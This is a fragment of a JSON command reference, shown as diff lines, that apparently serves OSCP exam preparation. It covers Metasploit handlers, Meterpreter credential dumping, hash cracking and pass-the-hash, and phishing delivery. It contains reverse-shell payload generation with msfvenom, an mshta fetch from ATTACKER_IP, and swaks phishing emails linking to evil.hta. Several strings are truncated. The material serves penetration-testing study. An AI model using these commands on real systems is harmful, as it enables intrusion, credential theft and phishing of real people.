+   "RULE 5: Document AS YOU GO. Terminal logging, screenshots, timestamps. Your report depends on it."
+  ]
+ },
+ {
+  "id": "v3-ref-6",
+  "phase": "Reference: Metasploit (1 Machine Only)",
+  "title": "⚠️ Metasploit Framework — RESTRICTED",
+  "cmds": [
+   "msfconsole -q",
+   "use exploit/multi/handler",
+   "set LHOST ATTACKER_IP\nset LPORT 443\nexploit -j"
+  ]
+ },
+ {
+  "id": "v3-ref-7",
+  "phase": "Reference: Metasploit (1 Machine Only)",
+  "title": "⚠️ Meterpreter post-exploitation",
+  "cmds": [
+   "getsystem",
+   "hashdump",
+   "load kiwi\ncreds_all"
+  ]
+ },
+ {
+  "id": "v3-ref-8",
+  "phase": "Reference: Report Writing",
+  "title": "Report structure & requirements",
+  "cmds": [
+   "ls /usr/share/offsec/templates/ 2>/dev/null || echo \"No local template on this Kali - download the current rep",
+   "libreoffice --writer oscp-report/OSCP-OS-XXXXX-Exam-Report.docx"
+  ]
+ },
+ {
+  "id": "v3-ref-9",
+  "phase": "Reference: Report Writing",
+  "title": "Screenshot checklist & submission",
+  "cmds": [
+   "cat /root/proof.txt && whoami && hostname && ip addr",
+   "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig"
+  ]
+ },
+ {
+  "id": "v3-rpt-0",
+  "phase": "Reference: Report Writing",
+  "title": "Per-machine report structure",
+  "cmds": [
+   "## Machine: $IP (hostname)\n### Service Enumeration\n### Vulnerability Discovery\n### Exploitation / Initial Acce",
+   "Include: exact nmap output, exact exploit/CVE used, modified exploit code (if any), commands run with output",
+   "Include: proof.txt content, whoami output, hostname, IP address — ALL in one screenshot",
+   "Include: remediation recommendation for each vulnerability found"
+  ]
+ },
+ {
+  "id": "v3-rpt-1",
+  "phase": "Reference: Report Writing",
+  "title": "Common report mistakes that lose points",
+  "cmds": [
+   "MISTAKE: screenshots show proof.txt but not whoami/hostname/IP in same shot",
+   "MISTAKE: 'I ran exploit X and got a shell' with no details",
+   "MISTAKE: AD set only shows DC proof, not intermediate machines"
+  ]
+ },
+ {
+  "id": "v3-ref-hashformats",
+  "phase": "Reference: Hash Formats",
+  "title": "Hash format cheat sheet — identify, crack, or pass",
+  "cmds": [
+   "hashid2 '<HASH>'",
+   "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt --force",
+   "impacket-psexec domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-ref-phish-office",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Office macro payloads (VBA)",
+  "cmds": [
+   "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o payload.exe",
+   "python3 -m http.server 80",
+   "nc -lvnp 443"
+  ]
+ },
+ {
+  "id": "v3-ref-phish-hta",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "HTA payloads (mshta.exe)",
+  "cmds": [
+   "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
+   "python3 -m http.server 80",
+   "mshta http://ATTACKER_IP/evil.hta"
+  ]
+ },
+ {
+  "id": "v3-ref-phish-lnk",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Shortcut (.lnk) payloads",
+  "cmds": [
+   "python3 -c \"\nimport struct\nimport sys\n# Minimal .lnk creator — set target to PowerShell command\nprint('Use Pow"
+  ]
+ },
+ {
+  "id": "v3-ref-phish-lib",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Library files (.library-ms) + WebDAV",
+  "cmds": [
+   "pip3 install wsgidav",
+   "mkdir /home/kali/webdav && wsgidav --host=0.0.0.0 --port=80 --root=/home/kali/webdav --auth=anonymous",
+   "cp payload.lnk /home/kali/webdav/"
+  ]
+ },
+ {
+  "id": "v3-ref-phish-email",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Phishing email delivery (swaks)",
+  "cmds": [
+   "swaks -t victim@domain.local -f attacker@domain.local --server $IP --body 'Please review the attached document",
+   "swaks -t victim@domain.local -f attacker@domain.local --server $IP --body 'Open the shared folder: \\\\ATTACKER_",
+   "swaks -t victim@domain.local -f attacker@domain.local --server $IP --body '<a href=\"http://ATTACKER_IP/evil.ht"
+  ]
+ }
+]
